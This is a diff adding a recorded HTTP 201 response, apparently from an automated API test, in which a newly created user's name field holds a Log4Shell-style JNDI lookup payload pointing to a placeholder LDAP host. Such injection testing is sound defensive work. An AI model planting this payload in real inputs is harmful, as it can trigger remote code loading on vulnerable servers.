@@ -1,0 +1,19 @@
+HTTP 201
+date: Mon, 21 Dec 2026 08:00:03 GMT
+server: uvicorn
+content-length: 168
+content-type: application/json
+location: /users/19
+x-content-type-options: nosniff
+x-frame-options: DENY
+cache-control: no-store
+x-request-id: 373f04b9d39642afa31523cf5027163d
+
+{
+  "id": 19,
+  "name": "N ${jndi:ldap://x.test/a}",
+  "email": "autotest_1ac82660_gw1_user_24@example.test",
+  "age": 41,
+  "role": "user",
+  "created_at": "2026-12-21T08:00:03.216686+00:00"
+}
